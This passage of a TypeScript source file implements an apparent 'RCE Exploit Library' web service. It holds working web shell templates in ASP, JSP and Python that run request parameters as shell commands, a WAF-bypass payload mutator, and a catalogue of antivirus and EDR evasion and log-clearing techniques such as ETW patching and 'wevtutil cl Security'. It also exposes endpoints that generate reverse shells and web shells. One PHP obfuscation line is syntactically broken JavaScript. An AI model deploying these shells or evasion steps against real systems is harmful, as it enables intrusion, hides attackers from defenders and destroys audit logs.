+   624→   624→Set o = Server.CreateObject("WSCRIPT.SHELL")
+   625→   625→Set oExec = o.Exec(Request("${pwd}"))
+   626→   626→Response.Write(oExec.StdOut.ReadAll())
+   627→   627→%>`
+   628→   628→    },
+   629→   629→    jsp: {
+   630→   630→      simple: () => `<%@ page import="java.util.*,java.io.*"%>
+   631→   631→<%
+   632→   632→Process p = Runtime.getRuntime().exec(request.getParameter("${pwd}"));
+   633→   633→BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+   634→   634→String line;
+   635→   635→while((line=br.readLine())!=null){ out.println(line); }
+   636→   636→%>`
+   637→   637→    },
+   638→   638→    python: {
+   639→   639→      simple: () => `#!/usr/bin/env python
+   640→   640→import cgi, subprocess, sys
+   641→   641→form = cgi.FieldStorage()
+   642→   642→cmd = form.getvalue('${pwd}','')
+   643→   643→if cmd:
+   644→   644→    print("Content-Type: text/html\n")
+   645→   645→    print(subprocess.check_output(cmd, shell=True))`
+   646→   646→    }
+   647→   647→  };
+   648→   648→  
+   649→   649→  const langShells = webshells[language];
+   650→   650→  if (!langShells) return { error: `Language not supported: ${language}` };
+   651→   651→  
+   652→   652→  const generator = langShells[type] || langShells['simple'];
+   653→   653→  let code = generator();
+   654→   654→  
+   655→   655→  if (obfuscation && language === 'php') {
+   656→   656→    // Apply PHP obfuscation
+   657→   657→    code = code.replace('system', 'sy'.'stem').replace('$_GET['$, '_'.$.'GET[\'');
+   658→   658→  }
+   659→   659→  
+   660→   660→  return {
+   661→   661→    language,
+   662→   662→    type,
+   663→   663→    code,
+   664→   664→    filename: `shell.${language === 'asp' ? 'asp' : language === 'aspx' ? 'aspx' : language}`,
+   665→   665→    warning: 'FOR AUTHORIZED TESTING ONLY'
+   666→   666→  };
+   667→   667→}
+   668→   668→
+   669→   669→// ============================================================================
+   670→   670→// WAF BYPASS TECHNIQUES
+   671→   671→// ============================================================================
+   672→   672→
+   673→   673→function generateWAFBypass(request: WAFBypassRequest): object {
+   674→   674→  const { payload, wafType } = request;
+   675→   675→  
+   676→   676→  const bypassTechniques: Record<string, Array<{name: string; payload: string; explanation: string}>> = {
+   677→   677→    cloudflare: [
+   678→   678→      {
+   679→   679→        name: 'Unicode Normalization',
+   680→   680→        payload: payload.replace(/cmd/g, 'c\u006dd'),
+   681→   681→        explanation: 'Cloudflare may not normalize Unicode before matching'
+   682→   682→      },
+   683→   683→      {
+   684→   684→        name: 'Case Variation',
+   685→   685→        payload: payload.toUpperCase(),
+   686→   686→        explanation: 'Try mixed case to bypass case-sensitive rules'
+   687→   687→      },
+   688→   688→      {
+   689→   689→        name: 'Chunked Transfer Encoding',
+   690→   690→        payload: '[Use chunked encoding with payload split across chunks]',
+   691→   691→        explanation: 'Split payload across chunks to avoid detection'
+   692→   692→      }
+   693→   693→    ],
+   694→   694→    modsecurity: [
+   695→   695→      {
+   696→   696→        name: 'HTTP Parameter Pollution',
+   697→   697→        payload: `${payload}&safe_param=test`,
+   698→   698→        explanation: 'Add legitimate params to lower risk score'
+   699→   699→      },
+   700→   700→      {
+   701→   701→        name: 'URL Encoding Variations',
+   702→   702→        payload: encodeURI(encodeURI(payload)),
+   703→   703→        explanation: 'Double URL encoding may bypass some rules'
+   704→   704→      },
+   705→   705→      {
+   706→   706→        name: 'Null Bytes',
+   707→   707→        payload: payload.replace(' ', '%00'),
+   708→   708→        explanation: 'Null bytes may terminate WAF string matching'
+   709→   709→      }
+   710→   710→    ],
+   711→   711→    aws_waf: [
+   712→   712→      {
+   713→   713→        name: 'Base64 Encoding',
+   714→   714→        payload: Buffer.from(payload).toString('base64'),
+   715→   715→        explanation: 'AWS WAF may not decode base64 before inspection'
+   716→   716→      },
+   717→   717→      {
+   718→   718→        name: 'Comment Insertion',
+   719→   719→        payload: payload.replace(/(\w)/g, '$1/**/'),
+   720→   720→        explanation: 'SQL-style comments may confuse parser'
+   721→   721→      }
+   722→   722→    ],
+   723→   723→    generic: [
+   724→   724→      {
+   725→   725→        name: 'Whitespace Manipulation',
+   726→   726→        payload: payload.replace(/ /g, '\t'),
+   727→   727→        explanation: 'Tabs instead of spaces may bypass regex'
+   728→   728→      },
+   729→   729→      {
+   730→   730→        name: 'Newline Injection',
+   731→   731→        payload: payload.replace(/;/g, ';\n'),
+   732→   732→        explanation: 'Newlines may break pattern matching'
+   733→   733→      },
+   734→   734→      {
+   735→   735→        name: 'Variable Obfuscation',
+   736→   736→        payload: `a=payload;${payload.split('=')[0]}=${payload.includes('=') ? payload.split('=')[1] : ''}`,
+   737→   737→        explanation: 'Indirect execution may bypass direct match'
+   738→   738→      }
+   739→   739→    ]
+   740→   740→  };
+   741→   741→  
+   742→   742→  const techniques = bypassTechniques[wafType] || bypassTechniques.generic;
+   743→   743→  
+   744→   744→  return {
+   745→   745→    originalPayload: payload,
+   746→   746→    wafType,
+   747→   747→    bypassOptions: techniques.map(t => ({
+   748→   748→      technique: t.name,
+   749→   749→      modifiedPayload: t.payload,
+   750→   750→      howItWorks: t.explanation,
+   751→   751→      successRate: 'Varies - requires testing against actual WAF'
+   752→   752→    })),
+   753→   753→    note: 'WAF bypass is an evolving field. Techniques may become ineffective as WAFs improve.'
+   754→   754→  };
+   755→   755→}
+   756→   756→
+   757→   757→// ============================================================================
+   758→   758→// DETECTION BYPASS METHODS
+   759→   759→// ============================================================================
+   760→   760→
+   761→   761→const detectionBypassMethods = [
+   762→   762→  {
+   763→   763→    category: "AV Evasion",
+   764→   764→    techniques: [
+   765→   765→      {
+   766→   766→        name: "Encryption",
+   767→   767→        description: "Encrypt payload, decrypt at runtime",
+   768→   768→        implementation: "AES/XOR encrypt shellcode, decrypt in memory before execution"
+   769→   769→      },
+   770→   770→      {
+   771→   771→        name: "Polymorphism",
+   772→   772→        description: "Mutate payload on each iteration",
+   773→   773→        implementation: "Change register usage, instruction ordering, NOP sleds"
+   774→   774→      },
+   775→   775→      {
+   776→   776→        name: "Metamorphism",
+   777→   777→        description: "Rewrite code while maintaining functionality",
+   778→   778→        implementation: "More complex than polymorphism, changes actual logic structure"
+   779→   779→      },
+   780→   780→      {
+   781→   781→        name: "Signature Removal",
+   782→   782→        description: "Remove known bad strings",
+   783→   783→        implementation: "Encode strings, build them at runtime, use hashing"
+   784→   784→      },
+   785→   785→      {
+   786→   786→        name: "Veil Framework",
+   787→   787→        description: "Automated AV evasion framework",
+   788→   788→        implementation: "Use Veil-Evasion or similar tools for automated bypass"
+   789→   789→      }
+   790→   790→    ]
+   791→   791→  },
+   792→   792→  {
+   793→   793→    category: "EDR Bypass",
+   794→   794→    techniques: [
+   795→   795→      {
+   796→   796→        name: "Syscalls Direct",
+   797→   797→        description: "Bypass userland hooks by calling syscalls directly",
+   798→   798→        implementation: "Use Syswhispers2/3 to generate direct syscall stubs"
+   799→   799→      },
+   800→   800→      {
+   801→   801→        name: "Unhooking",
+   802→   802→        description: "Remove EDR hooks from ntdll",
+   803→   803→        implementation: "Read clean ntdll from disk, overwrite hooked memory"
+   804→   804→      },
+   805→   805→      {
+   806→   806→        name: "DLL Unloading",
+   807→   807→        description: "Unload EDR DLLs from process",
+   808→   808→        implementation: "Find and FreeLibrary EDR instrumentation DLLs"
+   809→   809→      },
+   810→   810→      {
+   811→   811→        name: "Callback-Based Execution",
+   812→   812→        description: "Avoid CreateThread/QueueUserAPC monitoring",
+   813→   813→        implementation: "Use EnumWindows, CreateTimerQueueTimer, etc."
+   814→   814→      },
+   815→   815→      {
+   816→   816→        name: "Memory Allocation Tricks",
+   817→   817→        description: "Avoid RWX allocation detection",
+   818→   818→        implementation: "Allocate RW then change to RX, use shared sections"
+   819→   819→      }
+   820→   820→    ]
+   821→   821→  },
+   822→   822→  {
+   823→   823→    category: "Logging Bypass",
+   824→   824→    techniques: [
+   825→   825→      {
+   826→   826→        name: "Event Log Clearing",
+   827→   827→        description: "Clear Windows Event Logs",
+   828→   828→        implementation: "wevtutil cl System / wevtutil cl Security"
+   829→   829→      },
+   830→   830→      {
+   831→   831→        name: "Selective Deletion",
+   832→   832→        description: "Delete only relevant log entries",
+   833→   833→        implementation: "Parse ETW files, rewrite without targeted events"
+   834→   834→      },
+   835→   835→      {
+   836→   836→        name: "ETW Patching",
+   837→   837→        description: "Disable ETW logging at runtime",
+   838→   838→        implementation: "Patch EtwEventWrite in ntdll to return success immediately"
+   839→   839→      }
+   840→   840→    ]
+   841→   841→  }
+   842→   842→];
+   843→   843→
+   844→   844→// ============================================================================
+   845→   845→// HTTP REQUEST HANDLER
+   846→   846→// ============================================================================
+   847→   847→
+   848→   848→const server = Bun.serve({
+   849→   849→  port: PORT,
+   850→   850→  async fetch(req: Request): Promise<Response> {
+   851→   851→    const url = new URL(req.url);
+   852→   852→    const path = url.pathname;
+   853→   853→    
+   854→   854→    // Run middleware pipeline
+   855→   855→    const pipelineResult = middleware.runPipeline(req);
+   856→   856→    if (!pipelineResult.continue) {
+   857→   857→      return pipelineResult.response!;
+   858→   858→    }
+   859→   859→    
+   860→   860→    // Auth check for non-health endpoints
+   861→   861→    if (path !== '/health' && path !== '/') {
+   862→   862→      const authResult = checkAuth(req);
+   863→   863→      if (!authResult.authorized) {
+   864→   864→        logger.warn('Unauthorized access attempt', { path });
+   865→   865→        return middleware.createResponse(
+   866→   866→          { error: authResult.error, message: 'Authentication required' },
+   867→   867→          req,
+   868→   868→          { status: 401 }
+   869→   869→        );
+   870→   870→      }
+   871→   871→    }
+   872→   872→    
+   873→   873→    try {
+   874→   874→      // Health check
+   875→   875→      if (path === '/health' || path === '/') {
+   876→   876→        return middleware.createResponse({
+   877→   877→          status: 'ok',
+   878→   878→          service: 'SECURITI RCE Exploit Library (REAL)',
+   879→   879→          version: '2.0.0-real',
+   880→   880→          port: PORT,
+   881→   881→          totalCVEs: cveDatabase.length,
+   882→   882→          categories: ['Command Injection', 'Deserialization', 'SSTI', 'File Upload', 'XXE'],
+   883→   883→          warning: '⚠️ Contains REAL RCE techniques! Authorized use only!'
+   884→   884→        }, req);
+   885→   885→      }
+   886→   886→      
+   887→   887→      // ==========================================
+   888→   888→      // CVE DATABASE
+   889→   889→      // ==========================================
+   890→   890→      if (path === '/api/cves' && req.method === 'GET') {
+   891→   891→        const severity = url.searchParams.get('severity');
+   892→   892→        const category = url.searchParams.get('category');
+   893→   893→        
+   894→   894→        let filtered = [...cveDatabase];
+   895→   895→        if (severity) filtered = filtered.filter(c => c.severity === severity.toUpperCase());
+   896→   896→        if (category) filtered = filtered.filter(c => c.category.toLowerCase().includes(category.toLowerCase()));
+   897→   897→        
+   898→   898→        return middleware.createResponse({
+   899→   899→          total: filtered.length,
+   900→   900→          cves: filtered.map(c => ({
+   901→   901→            cveId: c.cveId,
+   902→   902→            title: c.title,
+   903→   903→            severity: c.severity,
+   904→   904→            cvss: c.cvss,
+   905→   905→            category: c.category,
+   906→   906→            affectedSoftware: c.affectedSoftware
+   907→   907→          }))
+   908→   908→        }, req);
+   909→   909→      }
+   910→   910→      
+   911→   911→      if (path.startsWith('/api/cves/') && req.method === 'GET') {
+   912→   912→        const cveId = path.split('/')[3];
+   913→   913→        const cve = cveDatabase.find(c => c.cveId.toLowerCase() === cveId.toLowerCase());
+   914→   914→        
+   915→   915→        if (!cve) return middleware.createResponse({ error: 'CVE not found' }, req, { status: 404 });
+   916→   916→        
+   917→   917→        logger.audit('CVE details accessed', {
+   918→   918→          action: 'VIEW_CVE_DETAILS',
+   919→   919→          resource: 'cve',
+   920→   920→          resourceId: cveId,
+   921→   921→          ip: req.headers.get('X-Forwarded-For'),
+   922→   922→          success: true
+   923→   923→        });
+   924→   924→        
+   925→   925→        return middleware.createResponse(cve, req);
+   926→   926→      }
+   927→   927→      
+   928→   928→      // ==========================================
+   929→   929→      // COMMAND INJECTION PAYLOADS
+   930→   930→      // ==========================================
+   931→   931→      if (path === '/api/payloads/command-injection' && req.method === 'GET') {
+   932→   932→        const os = url.searchParams.get('os') || 'linux';
+   933→   933→        const type = url.searchParams.get('type') || 'basic';
+   934→   934→        
+   935→   935→        const payloads = commandInjectionPayloads[os]?.[type] || commandInjectionPayloads.linux.basic;
+   936→   936→        
+   937→   937→        return middleware.createResponse({ os, type, count: payloads.length, payloads }, req);
+   938→   938→      }
+   939→   939→      
+   940→   940→      // ==========================================
+   941→   941→      // SSTI PAYLOADS
+   942→   942→      // ==========================================
+   943→   943→      if (path === '/api/payloads/ssti' && req.method === 'GET') {
+   944→   944→        const engine = url.searchParams.get('engine');
+   945→   945→        
+   946→   946→        if (engine && sstiPayloads[engine]) {
+   947→   947→          return middleware.createResponse({ engine, ...sstiPayloads[engine] }, req);
+   948→   948→        }
+   949→   949→        
+   950→   950→        return middleware.createResponse({
+   951→   951→          engines: Object.keys(sstiPayloads),
+   952→   952→          note: "Specify engine parameter to get payloads"
+   953→   953→        }, req);
+   954→   954→      }
+   955→   955→      
+   956→   956→      // ==========================================
+   957→   957→      // DESERIALIZATION CHAINS
+   958→   958→      // ==========================================
+   959→   959→      if (path === '/api/deserialization/chains' && req.method === 'GET') {
+   960→   960→        return middleware.createResponse({
+   961→   961→          total: deserializationChains.length,
+   962→   962→          chains: deserializationChains.map(c => ({
+   963→   963→            name: c.name,
+   964→   964→            library: c.library,
+   965→   965→            platform: c.platform,
+   966→   966→            hasGenerationCommand: !!c.generationCommand
+   967→   967→          }))
+   968→   968→        }, req);
+   969→   969→      }
+   970→   970→      
+   971→   971→      if (path.startsWith('/api/deserialization/chains/') && req.method === 'GET') {
+   972→   972→        const chainName = decodeURIComponent(path.split('/')[4]);
+   973→   973→        const chain = deserializationChains.find(c => c.name.toLowerCase().includes(chainName.toLowerCase()));
+   974→   974→        
+   975→   975→        if (!chain) return middleware.createResponse({ error: 'Chain not found' }, req, { status: 404 });
+   976→   976→        
+   977→   977→        return middleware.createResponse(chain, req);
+   978→   978→      }
+   979→   979→      
+   980→   980→      // ==========================================
+   981→   981→      // REVERSE SHELL GENERATION
+   982→   982→      // ==========================================
+   983→   983→      if (path === '/api/generate/reverse-shell' && req.method === 'POST') {
+   984→   984→        const body: ReverseShellRequest = await req.json();
+   985→   985→        
+   986→   986→        if (!body.type || !body.ip || !body.port) {
+   987→   987→          return middleware.createResponse({ error: 'type, ip, port required' }, req, { status: 400 });
+   988→   988→        }
+   989→   989→        
+   990→   990→        const result = generateReverseShell(body);
+   991→   991→        
+   992→   992→        logger.audit('Reverse shell generated', {
+   993→   993→          action: 'GENERATE_REVERSE_SHELL',
+   994→   994→          resource: 'reverse-shell',
+   995→   995→          ip: req.headers.get('X-Forwarded-For'),
+   996→   996→          success: true,
+   997→   997→          details: { type: body.type, targetIp: body.ip, targetPort: body.port }
+   998→   998→        });
+   999→   999→        
+  1000→  1000→        return middleware.createResponse(result, req);
+  1001→  1001→      }
+  1002→  1002→      
+  1003→  1003→      // ==========================================
+  1004→  1004→      // WEB SHELL GENERATION
+  1005→  1005→      // ==========================================
+  1006→  1006→      if (path === '/api/generate/webshell' && req.method === 'POST') {
+  1007→  1007→        const body: WebshellRequest = await req.json();
+  1008→  1008→        
+  1009→  1009→        if (!body.language) {
+  1010→  1010→          return middleware.createResponse({ error: 'language required' }, req, { status: 400 });
+  1011→  1011→        }
+  1012→  1012→        
+  1013→  1013→        const result = generateWebshell(body);
+  1014→  1014→        
+  1015→  1015→        logger.audit('Web shell generated', {
+  1016→  1016→          action: 'GENERATE_WEBSHELL',
+  1017→  1017→          resource: 'webshell',
+  1018→  1018→          ip: req.headers.get('X-Forwarded-For'),
+  1019→  1019→          success: !result.error,
+  1020→  1020→          details: { language: body.language, type: body.type }
+  1021→  1021→        });
+  1022→  1022→        
+  1023→  1023→        return middleware.createResponse(result, req);
+  1024→  1024→      }
+  1025→  1025→      
+  1026→  1026→      // ==========================================
+  1027→  1027→      // WAF BYPASS
+  1028→  1028→      // ==========================================
+  1029→  1029→      if (path === '/api/waf/bypass' && req.method === 'POST') {
+  1030→  1030→        const body: WAFBypassRequest = await req.json();
+  1031→  1031→        
+  1032→  1032→        if (!body.payload || !body.wafType) {
+  1033→  1033→          return middleware.createResponse({ error: 'payload and wafType required' }, req, { status: 400 });
+  1034→  1034→        }
+  1035→  1035→        
+  1036→  1036→        const result = generateWAFBypass(body);
+  1037→  1037→        
+  1038→  1038→        logger.info('WAF bypass requested', { wafType: body.wafType });
+  1039→  1039→        
+  1040→  1040→        return middleware.createResponse(result, req);
+  1041→  1041→      }
+  1042→  1042→      
+  1043→  1043→      // ==========================================
+  1044→  1044→      // DETECTION BYPASS METHODS
+  1045→  1045→      // ==========================================
+  1046→  1046→      if (path === '/api/bypass/methods' && req.method === 'GET') {
+  1047→  1047→        const category = url.searchParams.get('category');
+  1048→  1048→        
+  1049→  1049→        if (category) {
+  1050→  1050→          const cat = detectionBypassMethods.find(c => c.category.toLowerCase() === category.toLowerCase());
+  1051→  1051→          return middleware.createResponse(cat || { error: 'Category not found' }, req);
+  1052→  1052→        }
+  1053→  1053→        
+  1054→  1054→        return middleware.createResponse({
+  1055→  1055→          categories: detectionBypassMethods.map(c => c.category)
+  1056→  1056→        }, req);
+  1057→  1057→      }
+  1058→  1058→      
+  1059→  1059→      // 404 Handler
+  1060→  1060→      return middleware.createResponse({
+  1061→  1061→        error: 'Not Found',
+  1062→  1062→        endpoints: [
+  1063→  1063→          'GET /health',
+  1064→  1064→          'GET /api/cves',
+  1065→  1065→          'GET /api/cves/:cveId',
+  1066→  1066→          'GET /api/payloads/command-injection?os=&type=',
+  1067→  1067→          'GET /api/payloads/ssti?engine=',
+  1068→  1068→          'GET /api/deserialization/chains',
+  1069→  1069→          'GET /api/deserialization/chains/:chainName',
+  1070→  1070→          'POST /api/generate/reverse-shell',
+  1071→  1071→          'POST /api/generate/webshell',
+  1072→  1072→          'POST /api/waf/bypass',
+  1073→  1073→          'GET /api/bypass/methods?category='
+  1074→  1074→        ]
+  1075→  1075→      }, req, { status: 404 });
+  1076→  1076→      
+  1077→  1077→    } catch (error: any) {
+  1078→  1078→      logger.error('Request processing failed', error, { path });
+  1079→  1079→      return middleware.createResponse(
+  1080→  1080→        { error: error.message || 'Internal server error' },
+  1081→  1081→        req,
+  1082→  1082→        { status: 500 }
+  1083→  1083→      );
+  1084→  1084→    }
+  1085→  1085→  }
+  1086→  1086→});
+  1087→  1087→
+  1088→  1088→// ============================================================================
+  1089→  1089→// STARTUP
+  1090→  1090→// ============================================================================
+  1091→  1091→
+  1092→  1092→console.log(`
+  1093→  1093→╔═══════════════════════════════════════════════════════════════╗
+  1094→  1094→║                                                               ║
+  1095→  1095→║   💥 SECURITI RCE EXPLOIT LIBRARY (REAL)                     ║
+  1096→  1096→║   ─────────────────────────────                               ║
+  1097→  1097→║   Remote Code Execution Database                              ║
+  1098→  1098→║                                                               ║
+  1099→  1099→║   ⚠️  WARNING: Contains REAL RCE techniques!           ⚠️   ║
+  1100→  1100→║   For AUTHORIZED penetration testing only!                    ║
+  1101→  1101→║                                                               ║
+  1102→  1102→║   Features:                                                   ║
+  1103→  1103→║   • ${cveDatabase.length} Real CVE Entries                                  ║
+  1104→  1104→║   • Command Injection Payloads                                ║
+  1105→  1105→║   • SSTI Payloads (Jinja2, Freemarker, Velocity...)           ║
+  1106→  1106→║   • Deserialization Gadget Chains                             ║
+  1107→  1107→║   • Reverse Shell Generator                                   ║
+  1108→  1108→║   • Web Shell Generator                                       ║
+  1109→  1109→║   • WAF Bypass Techniques                                     ║
+  1110→  1110→║   • Detection Bypass Methods                                  ║
+  1111→  1111→║   • Authentication Required                                   ║
+  1112→  1112→║   • Full Audit Logging                                        ║
+  1113→  1113→║                                                               ║
+  1114→  1114→║   Port: ${PORT}                                                  ║
+  1115→  1115→║   Status: Running ✅                                          ║
+  1116→  1116→║                                                               ║
+  1117→  1117→╚═══════════════════════════════════════════════════════════════╝
+  1118→  1118→`);
+  1119→  1119→
+  1120→  1120→logger.info('RCE Exploit Library started', { port: PORT, mode: 'REAL', totalCVEs: cveDatabase.length });
+  1121→  1121→
+  1122→  1122→export { server };
+  1123→  1123→
